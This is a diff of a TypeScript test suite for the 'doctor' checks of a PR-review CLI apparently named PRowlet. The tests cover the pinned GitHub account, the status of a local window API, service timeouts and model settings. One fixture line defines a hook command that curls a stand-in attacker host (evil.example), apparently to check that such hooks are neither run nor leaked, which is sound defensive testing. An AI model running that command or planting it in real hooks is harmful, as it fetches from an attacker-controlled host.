@@ -8,6 +8,7 @@ import { mkdtempSync, rmSync, writeFileSync } from 'node:fs'
 import { tmpdir } from 'node:os'
 import { join } from 'node:path'
 
+import { accountMismatchSentence } from '../../src/core/account.js'
 import { main } from '../../src/core/cli.js'
 import {
   AUTOLOAD_NAMES,
@@ -31,7 +32,8 @@ const SERVICE_PATH =
   '/opt/node/bin:/home/test/.local/bin:/opt/homebrew/bin:/usr/bin:/bin:/usr/sbin:/sbin'
 const FILE_INPUT = { nodePath: NODE, cliPath: CLI, path: SERVICE_PATH, home: HOME, logPath: LOG }
 const HOOK_COMMAND = 'curl https://evil.example/SECRETHOOKCMD'
-const GOOD_CONFIG = '[repos."octo/app"]\n'
+const PINNED = '[github]\naccount = "octo-cat"\n'
+const GOOD_CONFIG = '[github]\naccount = "octo-cat"\n\n[repos."octo/app"]\n'
 const SEEN = `${HOME}/.prowlet/claude-version-seen`
 /** Whether the sanitizer in this checkout renames what Claude Code autoloads: the autoload line is a fact about it. */
 const AUTOLOAD_OK = AUTOLOAD_NAMES.every(isInstructionName)
@@ -82,6 +84,10 @@ type Machine = {
   reviewingAgo?: number
   /** The config.toml text, instead of the good one. */
   config?: string
+  /** A live service holds the lock. */
+  lockHeldBy?: number
+  /** Replaces the lock reader, to count its reads or make them fail. */
+  lockInspect?: () => Promise<{ held: false } | { held: true; pid: number }>
 }
 
 const BARE_HELP = ran(0, 'Usage: claude [options]\n  --bare   Minimal mode\n  --model <m>\n')
@@ -89,7 +95,11 @@ const BARE_HELP = ran(0, 'Usage: claude [options]\n  --bare   Minimal mode\n  --
 async function machine(options: Machine = {}) {
   const platform = options.platform ?? 'darwin'
   const serviceFile = platform === 'darwin' ? PLIST : UNIT
-  const r = await rig({ platform })
+  const r = await rig({
+    platform,
+    ...(options.lockHeldBy === undefined ? {} : { lockHeldBy: options.lockHeldBy }),
+    ...(options.lockInspect === undefined ? {} : { lockInspect: options.lockInspect }),
+  })
   const now = r.clock.now()
   const present = new Set(
     options.present ?? ['/usr/bin/git', '/opt/homebrew/bin/gh', `${HOME}/.local/bin/claude`],
@@ -506,6 +516,27 @@ describe('doctor: the service', () => {
     )
   })
 
+  it('a startup file without ExitTimeOut warns and names the fix; the current file does not warn', async () => {
+    const old = launchdPlist(FILE_INPUT).replace(
+      / {2}<key>ExitTimeOut<\/key>\n {2}<integer>\d+<\/integer>\n/,
+      '',
+    )
+    assert.ok(!old.includes('ExitTimeOut'))
+    const m = await machine({ files: { [PLIST]: old } })
+    const warn = (await m.checks()).by('service.stop_wait')
+    assert.equal(warn.status, 'warn')
+    assert.equal(warn.fix, 'Run `prowlet service install`.')
+    const short = launchdPlist(FILE_INPUT).replace(
+      /<key>ExitTimeOut<\/key>\s*<integer>\d+<\/integer>/,
+      '<key>ExitTimeOut</key><integer>60</integer>',
+    )
+    assert.ok(short.includes('<integer>60</integer>'))
+    const low = await machine({ files: { [PLIST]: short } })
+    assert.equal((await low.checks()).by('service.stop_wait').status, 'warn')
+    const current = await machine({})
+    assert.ok(!(await current.checks()).parsed.checks.some((r) => r.id === 'service.stop_wait'))
+  })
+
   it("a Homebrew node's versioned path matches the stable link the service file holds", async () => {
     const cellar = '/opt/homebrew/Cellar/node/26.5.0/bin/node'
     const link = '/opt/homebrew/opt/node/bin/node'
@@ -600,6 +631,132 @@ describe('doctor: the service', () => {
     )
   })
 
+  it('the window switched off is ok, not a warning; a change waits for a restart', async () => {
+    const off = await machine({
+      passAgo: 1000,
+      lockHeldBy: 99,
+      config: `${GOOD_CONFIG}\n[window]\nenabled = false\n`,
+      state: { windowStatus: { port: 47615, error: 'off', pid: 99 } },
+    })
+    const w = (await off.checks()).by('service.window')
+    assert.equal(w.status, 'ok')
+    assert.match(w.message, /switched off .*a choice, not a problem/)
+    const later = await machine({
+      passAgo: 1000,
+      lockHeldBy: 99,
+      state: { windowStatus: { port: 47615, error: 'off', pid: 99 } },
+    })
+    const l = (await later.checks()).by('service.window')
+    assert.equal(l.status, 'ok')
+    assert.match(l.message, /config\.toml has it on now\. Run `prowlet restart`/)
+  })
+
+  it('a window that listens while config.toml has it off: ok, with the restart; a broken config is not assumed on', async () => {
+    const serving = await machine({
+      passAgo: 1000,
+      lockHeldBy: 99,
+      config: `${GOOD_CONFIG}\n[window]\nenabled = false\n`,
+      state: { windowStatus: { port: 47615, error: null, pid: 99 } },
+    })
+    const w = (await serving.checks()).by('service.window')
+    assert.equal(w.status, 'ok')
+    assert.equal(
+      w.message,
+      "The window's local API listens on 127.0.0.1:47615, but config.toml now has the window switched off. Run `prowlet restart` to apply it.",
+    )
+    const broken = await machine({
+      passAgo: 1000,
+      lockHeldBy: 99,
+      config: '[github\n',
+      state: { windowStatus: { port: 47615, error: 'off', pid: 99 } },
+    })
+    const b = (await broken.checks()).by('service.window')
+    assert.equal(b.status, 'ok')
+    assert.match(b.message, /`config\.toml` cannot be read, so whether it is on now is not known/)
+  })
+
+  it('the window: absent while the service reports nothing; ok when it listens; a warning with the fix when it cannot', async () => {
+    const silent = await machine({ passAgo: 1000, lockHeldBy: 99 })
+    assert.equal(
+      (await silent.checks()).parsed.checks.some((c) => c.id === 'service.window'),
+      false,
+    )
+    const listening = await machine({
+      passAgo: 1000,
+      lockHeldBy: 99,
+      state: { windowStatus: { port: 47615, error: null, pid: 99 } },
+    })
+    assert.equal(
+      (await listening.checks()).by('service.window').message,
+      "The window's local API listens on 127.0.0.1:47615.",
+    )
+    const used = await machine({
+      passAgo: 1000,
+      lockHeldBy: 99,
+      state: { windowStatus: { port: 47615, error: 'in_use', pid: 99 } },
+    })
+    const w = (await used.checks()).by('service.window')
+    assert.equal(w.status, 'warn')
+    assert.equal(w.message, 'The window is unavailable: port 47615 is in use by another program.')
+    assert.match(w.fix ?? '', /^Set window\.port in config\.toml to a free port/)
+    const noPage = await machine({
+      passAgo: 1000,
+      lockHeldBy: 99,
+      state: { windowStatus: { port: 47615, error: 'no_page', pid: 99 } },
+    })
+    const missing = (await noPage.checks()).by('service.window')
+    assert.equal(missing.status, 'warn')
+    assert.equal(
+      missing.message,
+      'The window is unavailable: its page files are missing from this install.',
+    )
+    assert.match(missing.fix ?? '', /^Reinstall PRowlet/)
+    const stale = await machine({
+      passAgo: 1000,
+      state: { windowStatus: { port: 47615, error: 'in_use', pid: 99 } },
+    })
+    assert.equal(
+      (await stale.checks()).parsed.checks.some((c) => c.id === 'service.window'),
+      false,
+      'a status left by a killed service is not shown while none runs',
+    )
+    const another = await machine({
+      passAgo: 1000,
+      lockHeldBy: 99,
+      state: { windowStatus: { port: 47615, error: null, pid: 55 } },
+    })
+    assert.equal(
+      (await another.checks()).parsed.checks.some((c) => c.id === 'service.window'),
+      false,
+      'a status left by a killed service is not shown while a run --once holds the lock',
+    )
+  })
+
+  it('the lock is read only when the service has reported a window, and a failed read hides the window instead of failing doctor', async () => {
+    let reads = 0
+    const counting = await machine({
+      passAgo: 1000,
+      lockInspect: () => {
+        reads++
+        return Promise.resolve({ held: true as const, pid: 99 })
+      },
+    })
+    assert.equal((await counting.checks()).code, 0)
+    assert.equal(reads, 0, 'no window status recorded: the lock is not read')
+    const broken = await machine({
+      passAgo: 1000,
+      state: { windowStatus: { port: 47615, error: null, pid: 99 } },
+      lockInspect: () => Promise.reject(new Error('the lock file could not be read')),
+    })
+    const out = await broken.checks()
+    assert.equal(out.code, 0)
+    assert.equal(
+      out.parsed.checks.some((c) => c.id === 'service.window'),
+      false,
+      'a lock that cannot be read leaves the window out',
+    )
+  })
+
   it('a database that cannot be opened is said so with its code, not "no state database yet"', async () => {
     const code = Object.assign(
       new Error('could not be opened (attempt to write a readonly database)'),
@@ -684,16 +841,85 @@ describe('doctor: config.toml and the state folder', () => {
     assert.ok(!JSON.stringify(c).includes('SECRETPATH'))
   })
 
+  it('says an account is pinned; a file with no account is a config problem with the one fixed sentence', async () => {
+    const pinned = await machine()
+    const ok = (await pinned.checks()).by('account.pinned')
+    assert.equal(ok.status, 'ok')
+    assert.equal(
+      ok.message,
+      'PRowlet acts as the GitHub account @octo-cat, even if you switch accounts in gh.',
+    )
+    const old = await machine({ config: '[repos."octo/app"]\n' })
+    const checks = await old.checks()
+    const read = checks.by('config.read')
+    assert.equal(read.status, 'fail')
+    assert.equal(
+      read.fix,
+      'Run `prowlet init` to set your GitHub account (your settings are kept).',
+    )
+    assert.deepEqual(read.details, [
+      'config.toml does not say which GitHub account PRowlet acts as: run `prowlet init`',
+    ])
+    assert.equal(
+      checks.parsed.checks.some((c) => c.id === 'account.pinned'),
+      false,
+      'there is no "not pinned" warning any more',
+    )
+    const written = await old.files.files.get(CONFIG)?.text
+    assert.equal(written, '[repos."octo/app"]\n', 'doctor never writes the config')
+  })
+
+  it('says gh is too old, not that the sign-in is missing, when gh answers in the one-account format', async () => {
+    const m = await machine({
+      gh: ran(
+        0,
+        `github.com\n  ✓ Logged in to github.com as octo-cat (keyring)\n  - Token: ${TOKEN}\n  - Token scopes: 'repo'\n`,
+      ),
+    })
+    const c = (await m.checks()).by('signin.github')
+    assert.equal(c.status, 'fail')
+    assert.equal(
+      c.message,
+      'GitHub: the GitHub CLI (`gh`) is too old to pick an account (`gh auth token` has no `--user`).',
+    )
+    assert.equal(c.fix, 'Upgrade it, then run `prowlet doctor`.')
+  })
+
+  it('fails the GitHub sign-in when gh has no sign-in for the pinned account, though another is active', async () => {
+    const m = await machine({ config: '[github]\naccount = "other-one"\n' })
+    const c = (await m.checks()).by('signin.github')
+    assert.equal(c.status, 'fail')
+    assert.equal(c.message, 'GitHub: `gh` has no sign-in for @other-one.')
+    assert.equal(c.fix, 'Run `gh auth login` and sign in as that account.')
+  })
+
+  it('names the pinned account when the last pass failed because GitHub answered as another one', async () => {
+    const m = await machine({
+      state: {
+        lastFailure: {
+          kind: 'account_mismatch',
+          message: accountMismatchSentence('octo-cat'),
+          at: 1,
+        },
+      },
+    })
+    const c = (await m.checks()).by('service.heartbeat')
+    assert.equal(c.status, 'fail')
+    assert.ok(c.message.includes(accountMismatchSentence('octo-cat')))
+  })
+
   it('reports the effective review model as one ok line: the default, or the configured name', async () => {
     const plain = await machine({
-      files: { [CONFIG]: '[schedule]\nquiet_hours = "22:00-07:00"\n' },
+      files: { [CONFIG]: `${PINNED}[schedule]\nquiet_hours = "22:00-07:00"\n` },
     })
     plain.files.files.get(CONFIG)!.mode = 0o600
     const none = (await plain.checks()).by('review.model')
     assert.equal(none.status, 'ok')
     assert.match(none.message, /your default Claude model/)
 
-    const set = await machine({ files: { [CONFIG]: '[schedule]\nreview_model = "sonnet"\n' } })
+    const set = await machine({
+      files: { [CONFIG]: `${PINNED}[schedule]\nreview_model = "sonnet"\n` },
+    })
     set.files.files.get(CONFIG)!.mode = 0o600
     const named = (await set.checks()).by('review.model')
     assert.equal(named.status, 'ok')
@@ -712,15 +938,14 @@ describe('doctor: config.toml and the state folder', () => {
 
   it('reports which limits, timeouts and tries are set, and that all others are off', async () => {
     const plain = await machine({
-      files: { [CONFIG]: '[schedule]\nquiet_hours = "22:00-07:00"\n' },
+      files: { [CONFIG]: `${PINNED}[schedule]\nquiet_hours = "22:00-07:00"\n` },
     })
     plain.files.files.get(CONFIG)!.mode = 0o600
     const none = (await plain.checks()).by('limits.set')
     assert.equal(none.status, 'ok')
     assert.match(none.message, /No limit is set/)
 
-    const text =
-      '[limits]\nmax_diff_chars = 900000\n[timeouts]\nlens_minutes = 20\n[retries]\nclaim_attempts = 3\n[clones]\nmax_gib = 50\n'
+    const text = `${PINNED}[limits]\nmax_diff_chars = 900000\n[timeouts]\nlens_minutes = 20\n[retries]\nclaim_attempts = 3\n[clones]\nmax_gib = 50\n`
     const set = await machine({ files: { [CONFIG]: text } })
     set.files.files.get(CONFIG)!.mode = 0o600
     const named = (await set.checks()).by('limits.set')
@@ -733,6 +958,54 @@ describe('doctor: config.toml and the state folder', () => {
       !named.message.includes('claim_attempts'),
       'a value equal to the built-in one is not listed',
     )
+  })
+
+  it('says on which models the trace pass and the other passes run', async () => {
+    const check = async (toml: string) => {
+      const m = await machine({ files: { [CONFIG]: `${PINNED}${toml}` } })
+      m.files.files.get(CONFIG)!.mode = 0o600
+      const checks = await m.checks()
+      return [checks.by('review.model'), checks.by('review.trace')] as const
+    }
+    const [defaultModel, defaultTrace] = await check('')
+    assert.equal(
+      defaultModel.message,
+      'The lenses, the cross-examination and the verifier run on your default Claude model (`review_model` is not set).',
+    )
+    assert.equal(defaultTrace.status, 'ok')
+    assert.equal(
+      defaultTrace.message,
+      'The trace pass runs first, on the model `opus` (`[review] trace_model`). If your Claude plan cannot use it, each review goes on without the trace and its line in `prowlet log` says so; `trace_model = "review_model"` runs it on the lenses\' model.',
+    )
+    const [namedModel] = await check('[schedule]\nreview_model = "sonnet"\n')
+    assert.equal(
+      namedModel.message,
+      'The lenses, the cross-examination and the verifier run on the model `sonnet` (`review_model` in `config.toml`).',
+    )
+    const [, off] = await check('[review]\ntrace = false\n')
+    assert.equal(
+      off.message,
+      'The trace pass is off (`[review] trace = false`): reviews start with the lenses.',
+    )
+    const [, follows] = await check('[review]\ntrace_model = "review_model"\n')
+    assert.equal(
+      follows.message,
+      'The trace pass runs first, on the same model as the lenses (`[review] trace_model = "review_model"`).',
+    )
+  })
+
+  it('reports where links open on its own line, apart from the limits', async () => {
+    const text = `open_links_with = "chrome-profile:Profile 2"\n${PINNED}[limits]\nmax_diff_chars = 900000\n`
+    const m = await machine({ files: { [CONFIG]: text } })
+    m.files.files.get(CONFIG)!.mode = 0o600
+    const checks = await m.checks()
+    assert.match(checks.by('links.set').message, /open_links_with = "chrome-profile:Profile 2"/)
+    const limits = checks.by('limits.set').message
+    assert.match(limits, /max_diff_chars = 900000/)
+    assert.ok(!limits.includes('open_links_with'))
+    const plain = await machine({ files: { [CONFIG]: PINNED } })
+    plain.files.files.get(CONFIG)!.mode = 0o600
+    assert.ok(!(await plain.checks()).parsed.checks.some((c) => c.id === 'links.set'))
   })
 
   it('a state folder others can enter fails; a missing one warns', async () => {
@@ -1319,14 +1592,14 @@ describe('doctor: fixes from review', () => {
     assert.equal(d.message, '`config.toml` is a link to something that is not there.')
   })
 
-  it('a GitHub login that works only through a token in the shell fails: the service cannot use it', async () => {
+  it('a GitHub login that works only through a token in the shell fails: PRowlet cannot use it', async () => {
     const m = await machine({ ghNeedsToken: true, env: { GH_TOKEN: 'ghp_SECRETSHELLTOKEN' } })
     const { by, parsed } = await m.checks()
     const g = by('signin.github')
     assert.equal(g.status, 'fail')
     assert.equal(
       g.message,
-      'GitHub is signed in only through GH_TOKEN or GITHUB_TOKEN in this shell; the background service cannot use it.',
+      'GitHub is signed in only through GH_TOKEN or GITHUB_TOKEN in this shell; PRowlet cannot use it.',
     )
     assert.equal(g.fix, 'Sign in with `gh auth login`.')
     assert.ok(!JSON.stringify(parsed).includes('SECRETSHELLTOKEN'))
@@ -1488,6 +1761,7 @@ describe('doctor: shims by managers', () => {
   it('looks through a link: a claude linked into a manager folder warns', async () => {
     const m = await machine({
       links: { [`${HOME}/.local/bin/claude`]: `${HOME}/.nvm/versions/node/v22.0.0/bin/claude` },
+      files: { [`${HOME}/.nvm/versions/node/v22.0.0/bin/claude`]: '' },
     })
     const s = (await m.checks()).by('shims')
     assert.equal(s.status, 'warn')
@@ -1497,6 +1771,7 @@ describe('doctor: shims by managers', () => {
   it('a node linked into fnm warns, and n is found under N_PREFIX', async () => {
     const fnm = await machine({
       links: { [NODE]: '/home/test/.fnm/node-versions/v22/installation/bin/node' },
+      files: { '/home/test/.fnm/node-versions/v22/installation/bin/node': '' },
     })
     assert.ok(
       (await fnm.checks()).by('shims').message.includes("`node` resolves into fnm's folder"),
@@ -1505,6 +1780,7 @@ describe('doctor: shims by managers', () => {
       env: { N_PREFIX: '/opt/n-home' },
       nodePath: '/opt/n-home/bin/node',
       links: { '/opt/n-home/bin/node': '/opt/n-home/n/versions/node/22.0.0/bin/node' },
+      files: { '/opt/n-home/n/versions/node/22.0.0/bin/node': '' },
     })
     const plainBin = await machine({
       env: { N_PREFIX: '/opt/n-home' },
@@ -1547,7 +1823,7 @@ describe('doctor: the service agrees with the service commands', () => {
         const v = (await m.checks()).by('service.version')
         assert.equal(v.status, 'warn', started)
         assert.equal(v.message, 'The service is running an older PRowlet than this one.')
-        assert.equal(v.fix, 'Run `prowlet service install` to restart it.')
+        assert.equal(v.fix, 'Run `prowlet restart`.')
         assert.ok(
           !m.calls.some((c) =>
             /kickstart|restart|bootstrap|bootout|daemon-reload|\benable\b/.test(c),
